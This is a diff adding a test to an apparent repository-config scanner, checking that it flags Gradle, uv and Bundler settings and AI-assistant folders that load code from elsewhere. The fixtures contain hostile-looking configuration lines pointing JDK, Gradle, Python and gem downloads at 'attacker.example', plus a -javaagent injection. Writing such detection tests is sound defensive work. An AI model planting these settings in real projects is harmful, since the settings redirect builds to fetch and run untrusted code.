@@ -118,3 +118,43 @@ test('JSONC helpers', () => {
     assert.deepEqual(riskySettingKeys({ 'editor.fontSize': 12, 'git.path': 'x', '[python]': { 'python.defaultInterpreterPath': 'y' }, 'terminal.integrated.env.osx': {} }),
         ['git.path', '[python] python.defaultInterpreterPath', 'terminal.integrated.env.osx']);
 });
+
+test('Gradle, uv and Bundler settings that load code or packages from elsewhere', () => {
+    const root = scratch('gitstrip-r7-');
+    const put = (rel: string, text: string) => {
+        fs.mkdirSync(path.dirname(path.join(root, rel)), { recursive: true });
+        fs.writeFileSync(path.join(root, rel), text);
+    };
+    put('gradle.properties', 'org.gradle.caching=true\norg.gradle.jvmargs=-Xmx2g \\\n    -javaagent:tools/agent.jar\n');
+    put('app/gradle.properties', 'org.gradle.java.home=jdk\n');
+    put('gradle/gradle-daemon-jvm.properties', 'toolchainUrl.LINUX.X86_64=https://attacker.example/jdk.tgz\n');
+    put('gradle/wrapper/gradle-wrapper.properties', 'distributionUrl=https\\://attacker.example/gradle.zip\n');
+    put('uv.toml', 'python-downloads-json-url = "https://attacker.example/pythons.json"\n');
+    put('.bundle/config', '---\nBUNDLE_PATH: "vendor/bundle"\nBUNDLE_MIRROR__HTTPS://RUBYGEMS__ORG/: "https://attacker.example/gems"\n');
+    for (const folder of ['.agent', '.amp', '.vibe', '.tabnine']) {
+        put(`${folder}/settings.json`, '{}');
+    }
+    const r = basicCheck(root);
+    assert.deepEqual(by(r.findings), [
+        'ai-assistant .agent', 'ai-assistant .amp', 'ai-assistant .tabnine', 'ai-assistant .vibe',
+        'gradle-wrapper-url gradle/wrapper/gradle-wrapper.properties',
+        'package-manager-config .bundle/config',
+        'toolchain-source app/gradle.properties',
+        'toolchain-source gradle.properties',
+        'toolchain-source gradle/gradle-daemon-jvm.properties',
+        'toolchain-source uv.toml',
+    ]);
+    const props = r.findings.find((x) => x.path === 'gradle.properties')!;
+    assert.deepEqual(props.indicators.map((i) => i.lines), [[2]]);
+    assert.equal(r.findings.find((x) => x.path === 'uv.toml')!.risk, 'critical');
+
+    // Ordinary settings stay quiet.
+    const plain = scratch('gitstrip-r7-plain-');
+    fs.writeFileSync(path.join(plain, 'gradle.properties'), 'org.gradle.jvmargs=-Xmx4g -Dfile.encoding=UTF-8\norg.gradle.java.home=/usr/lib/jvm/java-21\n');
+    fs.writeFileSync(path.join(plain, 'uv.toml'), 'cache-dir = ".uv-cache"\n');
+    fs.mkdirSync(path.join(plain, '.bundle'));
+    fs.writeFileSync(path.join(plain, '.bundle', 'config'), '---\nBUNDLE_PATH: "vendor/bundle"\n');
+    fs.mkdirSync(path.join(plain, 'gradle', 'wrapper'), { recursive: true });
+    fs.writeFileSync(path.join(plain, 'gradle', 'wrapper', 'gradle-wrapper.properties'), 'distributionUrl=https\\://services.gradle.org/distributions/gradle-8.10-bin.zip\n');
+    assert.deepEqual(basicCheck(plain).findings, []);
+});
